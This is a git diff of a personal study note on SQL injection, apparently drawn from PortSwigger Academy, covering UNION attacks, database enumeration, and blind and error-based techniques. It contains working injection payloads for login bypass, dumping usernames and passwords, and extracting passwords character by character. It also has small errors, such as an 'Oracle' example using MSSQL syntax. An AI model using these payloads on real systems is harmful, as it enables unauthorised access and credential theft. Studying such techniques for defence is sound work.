@@ -1,7 +1,7 @@
 ---
 aliases:
   - SQLi
-draft: true
+draft: false
 tags:
   - vulnerabilities
   - SQL
@@ -82,27 +82,251 @@ What an attacker can do here is **login as any user** without needing a password
 SELECT * FROM users WHERE username = 'wiener'--' AND password = 'bluecheese'
 ```
 Tada, you're now logged in as wiener without having wiener's password. (Let's be real it was probably `yomom123` anyway).
-### Retrieving Data from Other Tables
+## UNION Attacks
 In cases where the application shows you the results of the SQL query, the attacker can use the keyword `UNION` to **append additional results** to the original query.
 
-FOr example, let's say the user inputs `Gifts`, resulting in:
-``` SQL
-SELECT name, description FROM products WHERE category = 'Gifts'
-```
-An attacker can change their input to `Gifts' UNION SELECT username, password FROM users--`, which translates to:
-``` SQL
-SELECT name, description FROM products WHERE category = 'Gifts' UNION SELECT username, password FROM users--
-```
-The first result is the original Gift products, but the 2nd will give us the username and passwords of all accounts. This is a basic example, [[#UNION Attacks]] goes into more detail.
-### Blind SQL Injection
-Many instances of SQL injection are blind, which means that we **don't see the results** of the query or the details of any database errors. This makes injection a bit more difficult.
+>[!Example]+ Basic UNION Attack
+>For a basic example, let's say the user inputs `Gifts`, resulting in:
+> ``` SQL
+> SELECT name, description FROM products WHERE category = 'Gifts'
+> ```
+> An attacker can change their input to `Gifts' UNION SELECT username, password FROM users--`, which translates to:
+> ``` SQL
+> SELECT name, description FROM products WHERE category = 'Gifts' UNION SELECT username, password FROM users--
+> ```
+> The first result is the original Gift products, but the 2nd will give us the username and passwords of all accounts. 
 
-Some related techniques (though they're a little abstract) include:
-- Changing the logic of the query to trigger a **detectable difference** in the application's response depending on the truth of a single condition.
-  This might involve injecting a new condition into some Boolean logic, or conditionally triggering an error such as a divide-by-zero.
-- Conditionally trigger a **time delay** in the processing of the query. This enables you to infer the truth of the condition based on the time that the application takes to respond.
-- Trigger an **out-of-band network interaction**, using OAST techniques. This is powerful and works in situations where the other techniques do not. 
-  Often, you can directly exfiltrate data via the out-of-band channel. For example, you can place the data into a DNS lookup for a domain that you control.
+But before you can carry out these attacks you must first meet two requirements:
+1. The new query must return the same **number of columns** as the old one.
+2. The **data types** in each column must be compatible with the output of the new query.
+
+Remember, we're viewing the results through the website, so the HTML acts as a container for the output of the query. If we try to put things the container can't fit or it wasn't meant for, naturally an error occurs.
+
+So *before* we actually carry out the attack, we usually find out:
+1. [[#Determine the Number of Columns|How many columns]] the original query returns.
+2. [[#Determine the Data Type|What are the data type]] each column is using.
+### Determine the Number of Columns
+#### ORDER BY
+The first method we can use is to inject a series of `ORDER BY` commands, incrementing the column number each time until an error occurs. 
+
+```
+' ORDER BY 1--
+' ORDER BY 2--
+' ORDER BY 3--
+...
+```
+
+This modifies the query so it orders the results differently, but we don't care about that. The **very last number before the error** would be the the actual column number. After all, if there are only 2 columns, `' ORDER BY 3--` makes no sense.
+
+>[!info]+ The Error Message
+>```
+>The ORDER BY position number 3 is out of range of the number of items in the select list.
+>```
+>The application might return this as well, but more often that not it'll just give you a generic error response, or return no results at all. As long as you see a visible difference in response, you can infer the number of columns.
+#### SELECT NULL
+The 2nd method is by spamming `UNION SELECT NULL--` until we stop getting an error.
+``` 
+' UNION SELECT NULL--
+' UNION SELECT NULL, NULL--
+' UNION SELECT NULL, NULL, NULL--
+...
+```
+This works because if the number on of nulls **don't exactly match** the number of columns, we get an error. We use `NULL` because it's compatible regardless of what data type the column returns.
+
+The error message it should return (which we may or may not see):
+``` 
+All queries combined using a UNION, INTERSECT or EXCEPT operator must have an equal number.
+```
+
+>[!Warning]+ This Method Can Fail
+>When the number of nulls matches the number of columns, the database returns an additional row in the result set, containing null values in each column, and this can **affect the HTTP response** depending on the application code.
+>
+>If you're lucky, you'll see some additional content in the reponse, like an extra row on the HTML table. Otherwise the null values might trigger a different error, like `NullPointerException`.
+>
+>In the worst case, it looks ==identical== to a response caused by the wrong number of nulls, rendering this ineffective.
+
+>[!Note]+ Database-Specific Syntax
+>Recall that on *Oracle*, every `SELECT` query must have the `FROM` keyword and a valid table, which we can use the built-in table `dual`.
+>So the payload would look like this instead:
+>```
+>' UNION SELECT NULL FROM dual--
+>```
+>Meanwhile, on *MySQL*, the comments need to have a space after the `--` or it fails.
+### Determine the Data Type
+After determining the number of required columns, you can probe each one and test if it holds the data type you want. We do this by submitting a series of `UNION SELECT` payloads that place a *string* value into each column.
+```
+' UNION SELECT 'a', NULL, NULL--
+' UNION SELECT NULL, 'a', NULL--
+' UNION SELECT NULL, NULL, 'a'--
+```
+If compatible, you'll see the response contain the injected string value (which in the example is `a`).
+
+If incompatible, you'll see an error, possibly with the message: 
+```
+Conversion failed when converting the varchar value 'a' to data type int.
+```
+### Retrieving Interesting Data
+So once we've got the number of columns and their data types, we can get to the fun stuff. Assume that:
+- Original query returns two columns that both return string.
+- Injection point is a quoted string within the `WHERE` clause.
+- Database has a table called `users` with columns `username` and `password`.
+
+We can retrieve the username and passwords with payload:
+```
+' UNION SELECT username, password FROM users--
+```
+>[!info] Knowing the Table Name and Columns
+>Of course, in a real scenario you probably wouldn't know what the table is called. There are ways to find out these kinds of structures, which we get into in [[#Examining the Database]].
+### Retrieving Multiple Values In a Single Column
+Let's say you only have one column that returns string, but you want to get the info from two or more columns. You could retrieve them one by one, but a different, simpler way is to **concatenate** the results together into one column using the `||` operator.
+``` 
+' UNION SELECT username || '~' || password FROM users--
+```
+This returns the username and passwords separated by `~`, like so:
+``` 
+administrator~s3cure
+wiener~peter
+carlos~montoya
+```
+>[!Warning] Database Syntax
+>The database syntax for concatenation differs based on the type, refer to [[#SQLI Database Type Cheatsheet]].
+
+## Examining the Database
+It's generally necessary to find out details about the database.
+- **Type & Version**
+  Different database types have different syntax.
+- **Database Contents**
+  Knowing all the table or column names helps identify where the data we want is stored and carry out certain commands.
+### Type & Version
+We can inject provider-specific queries to see if one sticks.
+
+| Database Type    | Query                     |
+| ---------------- | ------------------------- |
+| Microsoft, MySQL | `SELECT @@version`        |
+| Oracle           | `SELECT * FROM v$version` |
+| PostgreSQL       | `SELECT version()`        |
+>[!Example]- Oracle Example
+>``` 
+>'UNION SELECT @@version--
+>```
+>Which returns something like this if successful:
+>``` 
+>Microsoft SQL Server 2016 (SP2) (KB4052908) - 13.0.5026.0 (X64) 
+>Mar 18 2018 09:11:49 
+>Copyright (c) Microsoft Corporation 
+>Standard Edition (64-bit) on Windows Server 2016 Standard 10.0 <X64> (Build 14393: ) (Hypervisor)
+>```
+### Database Contents
+Most database types (except *Oracle* because it wants to be special) have a set of views called the information schema with info about the database.
+
+>[!Warning] Database Syntax
+>Once again, the command for displaying this looks different based on the database type, refer to [[#SQLI Database Type Cheatsheet]].
+
+>[!Example]+
+>```
+>SELECT * FROM information_schema.tables
+>```
+>Returns the output indicating 3 tables:
+>```
+>TABLE_CATALOG TABLE_SCHEMA TABLE_NAME TABLE_TYPE ===================================================== 
+>MyDatabase           dbo                    Products        BASE TABLE 
+>MyDatabase           dbo                    Users               BASE TABLE 
+>MyDatabase           dbo                    Feedback      BASE TABLE
+>```
+>``` 
+>SELECT * FROM information_schema.columns WHERE table_name = 'Users'
+>```
+>Returns the output indicating 3 columns:
+>``` 
+>TABLE_CATALOG TABLE_SCHEMA TABLE_NAME COLUMN_NAME DATA_TYPE ============================================================ MyDatabase            dbo                     Users                  UserId                int 
+>MyDatabase            dbo                     Users                Username       varchar 
+>MyDatabase            dbo                     Users                 Password        varchar
+>```
+## Blind SQLi
+Many instances of SQL injection are blind, which means that we **don't see the results** of the query or the details of any database errors. This makes injection a bit more **difficult**, since techniques like [[#UNION Attacks]] are no longer effective. 
+### Conditional Responses
+Consider an application that uses tracking cookies to gather analytics about usage. Request to the app include a cookier header like this:
+``` 
+Cookie: TrackingId=u5YD3PapBcR4lN3e7Tj4
+```
+The app uses the cookie as part of an SQL query to see see if this is a known user:
+``` 
+SELECT TrackingId FROM TrackedUsers WHERE TrackingId = 'u5YD3PapBcR4lN3e7Tj4'
+```
+If the tracking id is recognised, the app displays a "Welcome back!" response, otherwise no message is displayed. This query is vulnerable to sqli, but we won't see any results from the query, so it's blind. 
+
+However, because we can see a **different behaviour** (whether there's a welcome message) based on whether the query is successful, we can ==determine the answer to any single injected condition==, and extract data one piece at a time.
+
+To illustrate this, I modify the cookie with two conditions:
+``` 
+…xyz' AND '1'='1
+…xyz' AND '1'='2
+```
+The first one returns results ("Welcome back!") since `1=1` is true.
+The second then fails, and no welcome back message is displayed.
+
+Well, if I changed `1=1` to something like `(SELECT password FROM users WHERE username = 'adminstrator') = 'password'`, and it returns the welcome back message, I immediately know that the password for admin is password.
+
+Of course, that was a lucky guess, but if I break it down using `SUBSTRING` to ==systematically true-false each character==, then suddenly it's a lot more feasible.
+``` 
+xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) > 'm
+```
+This query selects the first character from the password for the administrator, and compared it's ASCII number with m. If it's true, it's larger than t, so we follow it up with:
+``` 
+xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) > 't
+```
+If we don't receive a message, we know it's less than t, and try the characters in between m and t, eventually sending:
+``` 
+`xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) = 's`
+```
+>[!Tip] Burpsuite Intruder
+>This is incredibly tedious to do by hand so you can use intruder to send mass payloads.
+
+> [!Info]- SQL `SUBSTRING` Format
+> `SUBSTRING (string, start, length)`
+> 1. `string` is the selected string, we can use a subquery to select a string from a table.
+> 2. `start` is the start position, first character in string is 1.
+> 3. `length` is the number of characters to extract.
+
+>[!Warning] Database Syntax
+>Some use `SUBSTR` instead, see [[#SQLI Database Type Cheatsheet]].
+### Error-based SQLi
+We use **error messages** to either extract or infer sensitive data from the database, even in blind.
+#### Trigger Specified Error
+Edit the tracking cookie:
+``` 
+xyz' AND (SELECT CASE WHEN (1=2) THEN 1/0 ELSE 'a' END)='a 
+xyz' AND (SELECT CASE WHEN (1=1) THEN 1/0 ELSE 'a' END)='a
+```
+First result evaluates to `'a'` which is fine.
+Second result evaluates to `1/0` which causes a divide-by-zero error.
+
+If the second result's error causes a difference in HTTP response, then ==error = injected condition true==, which we can exploit the same way as [[#Conditional Responses]].
+
+``` 
+xyz' AND (SELECT CASE WHEN (Username = 'Administrator' AND SUBSTRING(Password, 1, 1) > 'm') THEN 1/0 ELSE 'a' END FROM Users)='a
+```
+>[!Info] SQL Case Format
+>Case essentially is an if-else statement.
+>Syntax: `CASE WHEN condition1 THEN result1 ELSE default_result`
+#### Error Output Data
+A database misconfiguration can result in verbose error messages.
+For example:
+``` 
+Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = '''. Expected char
+```
+This straight up **shows us the whole query**! That's basically turning blind sql into a visible one! 
+
+We can also use `CAST ()` function, which converts one data type to another.
+``` 
+CAST ((SELECT example_column FROM example_table) AS int)
+```
+Since the data type is incompatible, it may cause an error like:
+``` 
+ERROR: invalid input syntax for type integer: "Example data"
+```
+This can be useful if a **character limit** prevents you from triggering [[#Conditional Responses]].
+### Time Delays
 ## Second Order SQLi
 
 | First Order SQLi                                                                                                    | Second Order SQLi                                                                                           |
@@ -114,31 +338,6 @@ Second Order SQLi is usually done by placing the input into into a database, but
 It often occurs in situations where developers are aware of SQL injection vulnerabilities, but only safely handle the *initial* placement of the input into the database. 
 
 Because all data within the database is implicitly trusted, there's no check when processing internal data, so the data gets handled unsafely.
-## Examining the Database
-Because core features of SQL are consistent across popular database platforms, SQLi *generally* works identically regardless of the database type. 
-
-But generally is doing a lot of heavy lifting in that sentence. Hence, there are still differences we need to keep in mind when finding SQLi vulns on different platforms, like:
-- String Concatenation Syntax
-- Comments
-- Batched (or stacked) queries
-- Platform-specific APIs
-- Error messages
-
-This is also why after finding a SQLi vuln, it's useful to ==get info about the database itself== to help exploit it. 
-
-We can query the version details for the database. Keep in mind that different methods work for different database types, so if an attack works we can then **infer** the database type from it.
-
-For instance, on *Oracle* you can execute:
-``` SQL
-SELECT * FROM v$version
-```
-It also helps if you identify what database tables exist, and the columns they contain. On most databases you can execute the following query to list the tables:
-```  SQL
-SELECT * FROM information_schema.tables
-```
->[!Tip]
->The [[SQLi Cheatsheet]] can come in handy for this.
-
 ## SQLi in Different Contexts
 While we commonly see the query being used to inject malicious SQL payload, SQL injection attacks can be delivered using **any controllable input** that is processed as a SQL query by the application. For example, some websites take input in *JSON* or *XML* format and use this to query the database.
 
@@ -154,9 +353,7 @@ SELECT * FROM information_schema.tables
 ```
 
 For detailed methods, see [[Attack Obfuscation using Encodings]].
-## UNION Attacks
-~~to be filled in~~
-## BLind SQLi
+## SQLI Database Type Cheatsheet
 ## SQLi Prevention
 # References
 [Portswigger Academy SQL Injection](https://portswigger.net/web-security/sql-injection)
